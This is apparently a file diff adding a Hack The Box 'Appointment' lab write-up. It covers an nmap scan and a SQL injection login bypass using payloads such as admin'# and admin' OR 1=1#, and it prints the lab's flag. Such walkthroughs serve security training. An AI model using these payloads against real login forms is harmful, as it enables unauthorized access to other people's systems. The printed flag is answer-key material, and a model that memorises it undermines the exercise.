@@ -1,0 +1,40 @@
+Hack The Box – Appointment
+Difficulty: Very Easy
+
+OS: Linux
+
+Category: SQL Injection
+1. Reconnaissance
+Scan the target using Nmap:
+Bashnmap -sC -sV 10.129.163.211
+Finding: Port 80 (HTTP) is open, running Apache httpd 2.4.38 ((Debian)).
+2. Web Enumeration
+Navigate to the web application in a browser:
+Texthttp://10.129.163.211
+Finding: A login page is presented (appointment system). Default credentials such as admin:admin do not work.
+3. SQL Injection Authentication Bypass
+The login form is vulnerable to SQL injection because user input is not properly sanitized.
+The backend query is effectively of the form:
+SQLSELECT * FROM users WHERE username='$username' AND password='$password'
+Inject a comment character to bypass the password check:
+
+Username: admin'#
+Password: (any value)
+
+This turns the query into:
+SQLSELECT * FROM users WHERE username='admin'# AND password='anything'
+The # comments out the rest of the query, so only the existence of the admin user is checked.
+Finding: Successfully logged in without knowing the password. The page returns the word Congratulations and displays the flag.
+4. Retrieve the Flag
+Flag:
+Texte3d0796d002a446c0e622226f42e9672
+5. Key Takeaways
+
+Port 80 is the standard HTTP port.
+Nmap (-sC -sV) is used to identify services and versions.
+Login forms that build SQL queries with unsanitized input are vulnerable to SQL Injection.
+The # character comments out the remainder of a line in MySQL/MariaDB.
+Classic authentication-bypass payload: admin'# (or variations such as admin'--  / admin' OR 1=1#).
+Always test for SQL injection on login forms when enumeration points to a database-backed application.
+
+Result: Successfully enumerated the web service, exploited a SQL injection vulnerability in the login form, and retrieved the HTB Appointment flag.
